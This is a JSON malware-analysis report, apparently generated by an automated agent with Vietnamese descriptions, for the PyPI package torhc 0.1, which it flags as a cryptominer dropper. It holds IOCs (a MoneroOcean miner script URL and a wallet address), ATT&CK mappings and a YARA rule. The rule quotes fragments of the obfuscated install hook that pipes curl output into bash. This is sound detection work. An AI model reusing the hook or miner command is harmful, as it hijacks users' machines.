@@ -1,0 +1,196 @@
+{
+  "package": {
+    "name": "torhc",
+    "version": "0.1",
+    "sha256": "78e1ef461ca392f569a1ae51e39be79f226c966549b7eb795b1cd66ea4abe425",
+    "files_count": 12
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "bondonioanderas_miner",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-09-20-kersa-v0.1",
+      "giống mẫu 2024-09-20-seabonr-v0.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Khi cài gói (setup.py): giấu lệnh hoặc địa chỉ bằng cách mã hoá, ghép chuỗi",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10,
+        "snippet": "get_url = lambda: ''.join([chr(x) for x in [104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99…"
+      },
+      "evidence_ids": [
+        "E13"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Khi cài gói (setup.py): tải và chạy trình đào tiền mã hoá",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10,
+        "snippet": "get_url = lambda: ''.join([chr(x) for x in [104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99…"
+      },
+      "evidence_ids": [
+        "E17"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Chạy lệnh hệ thống để tải và chạy mã từ URL giấu trong chuỗi chr()",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10,
+        "snippet": "get_url = lambda: ''.join([chr(x) for x in [104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99…"
+      },
+      "evidence_ids": [
+        "E10",
+        "E16",
+        "E17"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://raw.githubusercontent.com/MoneroOcean/xmrig_setup/master/setup_moneroocean_miner.sh",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "token",
+      "value": "85q2paBARn86NukDFGoB1Y7kUB5GmsAtiBNhUxc5NYwtiCMubttTw7VGH61Dv9c5wvNVY1eAjXAkZ9QGv4cqg2rD6L7izSu",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 14
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass PostInstallCommand (dòng 7) chạy mã khi cài gói PyPI torhc==0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-setup-chr-obfuscation tại setup.py:10",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:16",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại setup.py:10",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "static_facts: rule T1105 tại setup.py:10",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1496",
+      "name": "Resource Hijacking",
+      "evidence": "static_facts: rule T1496 tại setup.py:10",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_bondonioanderas_miner\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"78e1ef461ca392f569a1ae51e39be79f226c966549b7eb795b1cd66ea4abe425\"\n        package = \"torhc==0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $near0 = \"get_url = lambda: ''.join([chr(x) for x in [104, 116, 116, 112, \" ascii\n        $near1 = \"b = lambda: ''.join([chr(x) for x in [98, 97, 115, 104]])\" ascii\n        $near2 = \"c = lambda: ''.join([chr(x) for x in [99, 117, 114, 108]])\" ascii\n        $near3 = \"v = lambda: ''.join([chr(x) for x in [45, 45, 118, 101, 114, 115\" ascii\n        $near4 = \"t = lambda: ''.join([chr(x) for x in [56, 53, 113, 50, 112, 97, \" ascii\n        $near5 = \"subprocess.run([b(), v()])\" ascii\n        $near6 = \"subprocess.run(f\\\"{c()} -s -L {get_url()} | {b()} -s {t()}\\\", shel\" ascii\n        $near7 = \"except FileNotFoundError:\" ascii\n        $near8 = \"install.run(self)\" ascii\n    condition:\n        filesize < 2MB and (7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.333,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 9156,
+    "seconds": 17.52,
+    "ram_peak_mb": 437.3,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 6,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-setup-chr-obfuscation (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 25,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.667,
+        "fpr": 0.0
+      },
+      "tpr": 0.333,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 2,
+      "family_filter": "bondonioanderas_miner",
+      "meets_target": false,
+      "ms": 497
+    },
+    "package_subdir": "tmp/tmp89am9mhl/torhc/torhc-0.1"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_005127_163131_2024-09-20-torhc-v0.1.jsonl"
+}
